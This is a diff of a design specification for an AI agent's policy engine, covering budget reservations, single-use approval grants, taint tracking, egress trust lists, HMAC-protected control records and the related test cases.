 - B1 hard limits at tool-call time and turn start (tokens, turns, errors, unknown usage), boundary values (limit − 1,
   limit, limit + 1).
 - B2 soft thresholds: crossing raises SoftBudget once; a run grant at threshold t discharges t but not the next one.
@@ -2150,10 +2308,15 @@ Fast tier (`cargo nextest run -p daromadar-policy --lib`; no I/O; fixtures inlin
   cache field counts as 0; source = weakest of input/output.
 - B4 unknown usage: reservation charged in full; counter increments and resets; limit reached → Deny(UnknownUsage);
   `settle_orphans` after a simulated crash charges the open reservation of the crashed attempt and increments the
-  counter; the next attempt reserves anew.
+  counter; the next attempt reserves anew. `settle_orphans(AllOpen)` after a simulated crash during compaction with no
+  open attempt charges the auxiliary reservation; afterwards `view().tokens_reserved_open` (Cedar `run_tokens_reserved`) = 0, and a `try_reserve` of
+  exactly `hard_limit − used` succeeds.
 - B5 budget races: `assert_budget_store_contract!` against `MemBudgetStore` — 32 concurrent `try_reserve` calls where
   exactly k fit → exactly k succeed; reconcile/release/settle_orphans idempotent; state table §12.3; an auxiliary
-  reservation (`turn_id = None`) counts against the run's limit and records `BudgetReserved` without turn fields. Audit facts
+  reservation (`turn_id = None`) counts against the run's limit and records `BudgetReserved` without turn fields and
+  with its `aux_key`. `settle_orphans(Attempt)` leaves another open reservation of the same run (auxiliary) untouched,
+  and that reservation's later `reconcile` records the reported usage; `Aux` scope skips ids in `live`; all three
+  scopes are idempotent. These cases are part of `assert_budget_store_contract!`. Audit facts
   (§15): exactly k `BudgetReserved` facts and none for the rejected calls; one `BudgetReconciled` per reservation
   leaving `open`, with the terminal `state` and `usage_source = unavailable` for `released`/`charged_unknown`;
   idempotent repeats record none; `BreakerOpen{run_tokens}` once when `hard_reached` first becomes true and
@@ -2166,13 +2329,16 @@ Fast tier (`cargo nextest run -p daromadar-policy --lib`; no I/O; fixtures inlin
   can open (and record) again.
 - B7 cache-read cap flag.
 - A1 approval summary: all fields present; long strings truncated with hash; a planted secret in args is scrubbed
-  (using tijori-core's scrubber with a test secret); untrusted-origin text flagged; `program` shown as label only.
+  (using a fake `scrub` that replaces a planted test secret with `[REDACTED:test]`; the real-Scrubber path is
+  covered by spec 12's dispatcher tests); untrusted-origin text flagged; `program` shown as label only.
 - A2 expiry per trigger origin and kind: interactive and api → `ttl_interactive`; scheduled and followup →
   `ttl_unattended`; egress → `egress_card_ttl`; `expires_at_ms` equals the promise deadline.
 - A3 re-evaluation outcomes: Proceed (consumes once-grants in the claiming transaction), Blocked (new forbid after
   approval; grant revoked between decision and execution), NeedsNewApproval (taint grew), BindingChanged (recomputed
   digest differs, e.g. the page navigated during an inline wait); a second consumer of the same once-grant gets
-  Blocked. The §13.4 step 3 compare and retry needs the control store and the runtime, so its tests are spec 13's
+  Blocked. Sibling calls: two call ids with identical arguments and binding (equal `call_digest`) and one AllowOnce
+  decision for the first. The sibling gets `Ask` (once with a Read-class tool, once with an Effect-class tool), and
+  exactly one `grant.consumed` and one handler execution happen. The §13.4 step 3 compare and retry needs the control store and the runtime, so its tests are spec 13's
   (`assert_control_store_contract!`: a taint bit added, a trusted or workspace origin added, or a discharging grant
   revoked or expired between evaluation and claim → `StaleState { entity: "recheck_basis" }`, nothing written) and
   spec 12's (the retry evaluates the new state, e.g. `NeedsNewApproval` for added taint; three stale claims →
@@ -2215,7 +2381,7 @@ executed) are spec 12's.
 - File-watcher hot reload; deny-grants ("always deny" from a card); content-origin taint exemptions (no origin's
   content is treated as trusted); per-argument data templates for tainted GETs beyond exact-origin grants.
 - Multi-user policies and roles other than `owner`.
-- Wildcard origins in `[trust].origins`.
+- Wildcard origins in `[trust].origins` or `[trust].tool_origins`.
 - Per-command policy for `workspace_exec` (the tool runs a shell; no argv form in v1).
 
 ## Decisions taken in this spec
@@ -2245,25 +2411,36 @@ executed) are spec 12's.
   the run's taint empty (the one that sets `FILE_FROM_NETWORK`, spec 13 §10.5 `record_workspace_connection`) stays
   usable for workspace egress in that run (`runs.workspace_origins`, never inherited, never used for tool-level
   destinations); a connection authorised while clean but committing later is not recorded (spec 06 §6.6). Default `[trust].origins` = the eleven package-registry
-  origins of §6.1, editable.
+  origins of §6.1, editable, trusted for workspace egress only (class 3w); tool-level trust comes from
+  `[trust].tool_origins` (default empty).
 - Control-row MACs (resolution B7): grants and policy versions carry an HMAC under
   `derive_subkey("daromadar.control-mac/v1")` over `grant_digest` / `version_digest`, verified on every read,
   through `daromadar_types::control_mac::ControlMacKey`, the single control-MAC port (spec 13 §6.10; spec 12 uses it
   for approvals, schedules and skills).
   Sealed vault: grants are treated as absent (calls fall back to Ask), no grant can be inserted, reloads are refused,
-  and the active policy is the last version activated this boot, else `builtin_balanced`. A compile error still
+  and the active policy is the last version activated this boot, else `builtin_balanced`; when the file's compiled
+  hash differs from the built-in's, a sealed hold parks runs until unseal. A compile error still
   makes the engine `Unavailable` (a sealed vault never loosens fail-closed loading). Tamper evidence is recorded as
   `control.mac_invalid`. Host-root rotation: the daemon exports the old `daromadar.control-mac/v1` sub-key, holds
   `ControlMacKey` sealed during the switch, verifies every MAC'd row of the five tables under the old key and
   re-MACs only `Valid` rows (one transaction per table, spec 13 `ControlStore::remac_rows`, spec 08
   `control.mac_rekeyed`); invalid rows stay findings; a crash mid-way or a rotation by the standalone `tijori` CLI
-  leaves the remaining rows `Invalid`, recovered by deciding or creating them again.
+  leaves the remaining rows `Invalid`, recovered by deciding or creating them again. The daemon's only rotation
+  entry point is spec 09 `VaultService::rekey` (`daromadar vault rekey`, `POST /api/v1/vault/rekey`).
 - `Decision` is defined in `daromadar-policy` (spec 00 §15); the store traits return this crate's own `StoreError`
   (`KeyUnavailable`, `Corrupt`, …), `ConsumeError` and `ReloadError`.
-- Auxiliary model calls (tribunal, compaction) reserve budget with `turn_id = None` (spec 12 D-10, spec 13).
+- Auxiliary model calls (tribunal, compaction) reserve budget with `turn_id = None` and a durable `aux_key`
+  (`compact:<n>`, `tribunal:approval:<id>`, `tribunal:plan:<message_id>`; spec 12 D-10, spec 13). Orphan settlement
+  is scoped (`OrphanScope::{Attempt, Aux, AllOpen}`): per abandoned attempt, per auxiliary key before that step
+  re-runs (skipping live ids), and once over all open rows at startup before the worker starts. A run-wide sweep is
+  never used while this process may hold live reservations, so a crash during compaction or a tribunal review cannot
+  strand a reservation.
 - `TaintStepUp` grants also require `run.taint ⊆ grant.taint_snapshot` (stricter than "created after taint").
 - `TaintStepUp` and `SoftBudget` grants are capped to run scope; AlwaysAllowScoped is not offered for
-  `schedule_manage`, `workspace_exec`, interpreter binaries or `dev_effect`; AllowOnce is a single-use digest grant.
+  `schedule_manage`, `workspace_exec`, interpreter binaries or `dev_effect`; AllowOnce is a single-use digest grant
+  bound to the approved call: `GrantScope::Once { run_id, call_id }` (stored as `once_call_id`, `grant_digest` tag
+  18, vector GD2). It matches only in that call's §13.4 re-check (`EvalInput.execution_recheck`), never in an ordinary
+  evaluation or for a sibling call with the same digest, and `consume_once` requires the matching `call_id`.
 - Strict preset: network reads allowed only to the trusted host set regardless of taint.
 - Blocked address ranges: one table in `daromadar_types::netblocks` (content owned by spec 06 §6.4) read by both the
   proxy and the guardrail generator; three IP forbids by override class; `operator_allowlisted` context fact; one
@@ -2276,12 +2453,17 @@ executed) are spec 12's.
   reconciler, and a run's terminal transaction cancels its pending cards (`run_finished`).
 - The egress seam `ConnectAuthorizer` (proxy and http_request) is implemented in `daromadar-runtime`
   (`egress_auth`) over `evaluate_connection`; the `http_request` connection uses `source = "daemon_tool"` (spec 06
-  owns the trait; there is no HopAuthorizer). `http_request` and `Provider` never follow redirects.
+  owns the trait; there is no HopAuthorizer). `http_request` and `Provider` never follow redirects. The HttpClient
+  evaluates every request and every followed hop on a connection used by that request only (spec 06 §7.1): no pooled
+  or multiplexed connection carries a request that was not itself evaluated.
 - Audit integrity hold (resolution B6, spec 08 §6.4): not part of policy evaluation. There is no
   `DenyReason::AuditIntegrity`, no `EvalInput` hold field and no `PolicyRequest.tool_class`; spec 12 §6.2 step 4c
   and §7.5 step 0 refuse Effect calls through `AuditIntegrity::effects_suspended(ws)` before `evaluate`, spec 08
   records `tool_call.denied { reason: audit_integrity }` without an `evaluation`, and spec 16 §6.6 owns the model
   text. This crate only classifies `reason_code` `audit_integrity` as `PolicyDenied` for the breaker (§12.6).
+- `browser_back` is bound to spec 06's `PlaywrightBridge::back_target` origin (spec 16 refuses a back with no known
+  target, and withholds the result when the landed origin differs). `Origin::"null"` is never grantable: only AllowOnce
+  and Deny are offered for it, `null` constraints never match, and `[trust].origins` / `--trust` reject it.
 - Trusted host set: only scheme-qualified URLs are extracted from task text; browser sub-resource origins never join;
   a model-directed origin joins only if its own call left the run untainted (empty in practice with v1 taint sources).
 - Derived runs (followup, continuation, schedule-fired) start with the parent's taint and trusted set;
@@ -2297,8 +2479,8 @@ executed) are spec 12's.
   `binding_changed` and `audit_integrity` as `PolicyDenied` (`guardrail` includes the handler guardrails `vault_pin`,
   `secret_in_text`, `egress`), `owner` as `OwnerDenied`.
 - Budget defaults (§12.1); cache reads not charged against `max_run_tokens`; unknown usage charged at the reservation
-  with a consecutive-unknown limit; one reservation per turn attempt; crashed attempts settled by `settle_orphans`
-  as unknown usage; reservation = max(floor, previous turn's charge, caller's estimate). `turn_count` (spec 13
+  with a consecutive-unknown limit; one reservation per turn attempt; crashed attempts and auxiliary calls settled
+  by scoped `settle_orphans` (§12.3) as unknown usage; reservation = max(floor, previous turn's charge, caller's estimate). `turn_count` (spec 13
   `turns_used`) counts each `turn_no` once, when the first attempt of it that ends other than `not_started` finishes
   through `end_turn`, so a turn re-run after a crash is still counted (§12.2). Usage is
   `daromadar_types::usage::Usage` with GenAI names; the per-turn cap key is renamed
@@ -2328,6 +2510,11 @@ executed) are spec 12's.
   `daromadar_policy::assert_budget_store_contract!`; traits `GrantStore`, `BudgetStore`, `PolicyVersionStore` are the
   only definitions, used by spec 13's `ControlStore` as supertraits and implemented by `daromadar-store-pg`.
 - `[lint].flag_binaries` is advisory (card warning only, keyed on the display label).
+- `paths = ["<dir>/**"]` covers `<dir>` itself, the same set as a `PathPrefix` grant. Forbid and ask `paths` rules
+  on `workspace_read` also match recursive reads (`list_dir`, `glob`, `grep`) whose base is an ancestor of the
+  protected path; allow rules never do. `paths` rules warn `PathsNotExclusive` while `workspace_exec` is allowed.
+  Cedar string literals escape control characters. IPv6 origins are bracketed (the `host` fact is not). A
+  `SoftBudget` grant's `AnyResource` matches every action.
 - No new crates.
 - The spec runs past the brief's 1,100-line target because the full generated Cedar for the guardrails and both
   presets is included verbatim and is also the snapshot fixture for test S2.
@@ -2360,13 +2547,11 @@ executed) are spec 12's.
 - Added policy versions with hashes, schema validation at load, fail-closed loading, egress checks through the same
   evaluator, taint provenance, re-evaluation before execution, approval expiry, friction suggestions, and MACs on
   grant and policy-version rows (the draft stored grants unauthenticated in "Postgres/Valkey").
+- The sealed fallback can no longer be looser than `policy.toml`: files that differ from the built-in hold runs until
+  unseal (B7 kept).
 
 ## Open questions
 
 - Whether browser sub-resource egress should be limited further for tainted runs (for example to the eTLD+1 of the
   top-level page) — this needs a registrable-domain rule without the Public Suffix List (brief §9) and is left to
   spec 14's residual-risk review.
-- Sealed-vault fallback (§9.5, resolution B7): with the default manual unseal, every daemon start runs on
-  `builtin_balanced` until the owner unseals. For an owner whose `policy.toml` uses `preset = "strict"` or extra
-  forbids, that is looser than the file. Should the fallback instead be `strict` (or "the file's policy, unrecorded")
-  when the file compiles? The resolution names balanced; this spec follows it.
